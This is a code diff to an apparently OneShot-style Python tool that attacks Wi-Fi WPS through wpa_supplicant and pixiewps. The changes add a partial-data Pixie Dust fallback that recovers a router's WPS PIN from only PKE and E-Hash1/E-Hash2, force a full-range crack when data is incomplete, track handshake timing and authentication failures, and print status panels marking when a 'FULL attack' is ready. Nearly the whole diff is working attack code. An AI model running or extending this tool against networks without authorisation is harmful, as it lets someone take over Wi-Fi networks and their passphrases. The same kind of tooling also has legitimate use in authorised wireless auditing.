@@ -1790,8 +2368,35 @@ class PixiewpsData:
         self.__init__()
 
     def got_all(self):
+        """True when all fields required for a standard Pixie Dust attack are present."""
         return (self.pke and self.pkr and self.e_nonce and self.authkey
                 and self.e_hash1 and self.e_hash2)
+
+    def partial_ok(self) -> bool:
+        """True when the minimum fields for a partial Pixie Dust attempt exist.
+
+        A partial attempt needs at minimum PKE + E-Hash1 + E-Hash2.
+        Some pixiewps modes (particularly for Ralink/MediaTek chipsets) can
+        recover the PIN from just these three fields when the AP uses a weak
+        RNG.  This is attempted as a fallback when got_all() is False.
+        """
+        return bool(self.pke and self.e_hash1 and self.e_hash2)
+
+    def missing_critical(self) -> List[str]:
+        """Return a list of critical-path field names that are still missing.
+
+        Used by __runPixiewps to explain partial-data failures and give the
+        operator actionable advice about which fields could not be extracted.
+        """
+        must = [
+            ('PKE',     self.pke),
+            ('PKR',     self.pkr),
+            ('E-Hash1', self.e_hash1),
+            ('E-Hash2', self.e_hash2),
+            ('AuthKey', self.authkey),
+            ('E-Nonce', self.e_nonce),
+        ]
+        return [name for name, val in must if not val]
 
     def get_pixie_cmd(self, full_range=False, mode=None):
         """Build a pixiewps command string."""
@@ -1812,22 +2417,47 @@ class PixiewpsData:
         return pixiecmd
 
     def summary(self) -> str:
-        """Return a summary of which fields are collected."""
-        fields = [
-            ('PKE',    bool(self.pke)),
-            ('PKR',    bool(self.pkr)),
-            ('E-Nonce',bool(self.e_nonce)),
-            ('AuthKey',bool(self.authkey)),
-            ('E-Hash1',bool(self.e_hash1)),
-            ('E-Hash2',bool(self.e_hash2)),
-            ('R-Nonce',bool(self.r_nonce)),
-            ('E-S1',   bool(self.e_s1)),
-            ('E-S2',   bool(self.e_s2)),
+        """Return a colour-coded summary of collected vs missing Pixie Dust fields.
+
+        Critical fields (PKE, E-Hash1/2, AuthKey, E-Nonce) are marked with ✓/✗;
+        optional fields (PKR, R-Nonce, E-S1/2) are shown separately so the
+        operator can immediately see whether a partial or full attack is viable.
+        """
+        critical = [
+            ('PKE',     self.pke),
+            ('E-Hash1', self.e_hash1),
+            ('E-Hash2', self.e_hash2),
+            ('AuthKey', self.authkey),
+            ('E-Nonce', self.e_nonce),
         ]
-        ok_fields  = [n for n, v in fields if v]
-        bad_fields = [n for n, v in fields if not v]
-        return (f"  Collected : {', '.join(ok_fields) if ok_fields else 'none'}\n"
-                f"  Missing   : {', '.join(bad_fields) if bad_fields else 'none'}")
+        optional = [
+            ('PKR',     self.pkr),
+            ('R-Nonce', self.r_nonce),
+            ('E-S1',    self.e_s1),
+            ('E-S2',    self.e_s2),
+        ]
+
+        def _sym(val):
+            if _USE_COLOR:
+                return f'{green}✓{reset}' if val else f'{red}✗{reset}'
+            return '[Y]' if val else '[N]'
+
+        crit_parts = [f'{_sym(v)} {n}' for n, v in critical]
+        opt_parts  = [f'{_sym(v)} {n}' for n, v in optional]
+
+        got_crit  = sum(1 for _, v in critical if v)
+        crit_bar  = f'{got_crit}/{len(critical)} critical'
+
+        if self.got_all():
+            status = f'{green}FULL attack ready{reset}' if _USE_COLOR else 'FULL attack ready'
+        elif self.partial_ok():
+            status = f'{yellow}PARTIAL attack possible{reset}' if _USE_COLOR else 'PARTIAL attack possible'
+        else:
+            status = f'{red}Insufficient data{reset}' if _USE_COLOR else 'Insufficient data'
+
+        return (f"  Status    : {status} ({crit_bar})\n"
+                f"  Critical  : {',  '.join(crit_parts)}\n"
+                f"  Optional  : {',  '.join(opt_parts)}")
 
 
 # -- Connection status tracker ---------------------------------------------------
@@ -1835,16 +2465,20 @@ class ConnectionStatus:
     """Tracks the WPS exchange state as lines are consumed from wpa_supplicant."""
 
     __slots__ = ('status', 'last_m_message', 'bssid', 'essid',
-                 'wpa_psk', 'wps_locked', 'lock_wait')
+                 'wpa_psk', 'wps_locked', 'lock_wait', 'm_message_time',
+                 'attempt_start_time', 'auth_failures')
 
     def __init__(self):
-        self.status         = ''
-        self.last_m_message = 0
-        self.bssid          = ''
-        self.essid          = ''
-        self.wpa_psk        = ''
-        self.wps_locked     = False
-        self.lock_wait      = 0
+        self.status            = ''
+        self.last_m_message    = 0
+        self.bssid             = ''
+        self.essid             = ''
+        self.wpa_psk           = ''
+        self.wps_locked        = False
+        self.lock_wait         = 0
+        self.m_message_time    = 0.0   # wall-clock time of last M-message receipt
+        self.attempt_start_time= 0.0   # wall-clock time this attempt began
+        self.auth_failures     = 0     # consecutive authentication failures
 
     def isFirstHalfValid(self) -> bool:
         return self.last_m_message > 5
@@ -2047,6 +2681,7 @@ class Companion:
                     n = int(m.group(1)) if m else 0
                     if n:
                         self.connection_status.last_m_message = n
+                        self.connection_status.m_message_time = time.time()
                         print(info + ' Sending WPS Message M{}...'.format(n))
                 except (IndexError, ValueError, AttributeError):
                     pass
@@ -2057,6 +2692,7 @@ class Companion:
                     n = int(m.group(1)) if m else 0
                     if n:
                         self.connection_status.last_m_message = n
+                        self.connection_status.m_message_time = time.time()
                         print(info + ' Received WPS Message M{}'.format(n))
                         if n == 5:
                             print(f'{ok} First half of PIN is valid')
@@ -2229,6 +2865,20 @@ class Companion:
             sl = r.stdout.lower()
             might = 'might' in sl and 'vulnerable' in sl
             return pin, might
+
+        # Pre-flight: verify we have enough data to attempt a Pixie Dust crack
+        if not self.pixie_creds.got_all():
+            missing = self.pixie_creds.missing_critical()
+            if not self.pixie_creds.partial_ok():
+                print(f'\n{err} Insufficient Pixie Dust data -- attack aborted.')
+                print(f'{info} Missing critical fields : {", ".join(missing)}')
+                print(f'{info} The AP may have rejected the exchange before M3.')
+                print(f'{info} Ensure wpa_supplicant reaches at least M4 (E-Hash1/E-Hash2).')
+                print(f'{info} Re-run with -K for a fresh handshake collection attempt.')
+                return False
+            print(f'\n{warn} Partial Pixie Dust data (missing: {", ".join(missing)})')
+            print(f'{info} Attempting partial-mode attack -- using --force for best coverage...')
+            full_range = True   # always escalate to --force for partial data
 
         # Pass 1: auto-detect (no --mode flag)
         cmd = self.pixie_creds.get_pixie_cmd(full_range=full_range)
@@ -3142,6 +3792,10 @@ class WiFiScanner:
     def prompt_network(self) -> Tuple[str, str]:
         os.system('clear')
         print(_load_banner())
+        _print_startup_panel(
+            interface=self.interface,
+            csv_path=os.path.join(os.path.dirname(os.path.realpath(__file__)), 'pins.csv')
+        )
 
         networks = self.iw_scanner()
         if not networks:
@@ -4293,6 +4947,11 @@ if __name__ == '__main__':
                               prefer_close=getattr(args, 'prefer_close', False))
         os.system('clear')
         print(_load_banner())
+        _print_startup_panel(
+            interface=args.interface,
+            args=args,
+            csv_path=os.path.join(os.path.dirname(os.path.realpath(__file__)), 'pins.csv')
+        )
         scanner.scan_only()
         sys.exit(0)
 
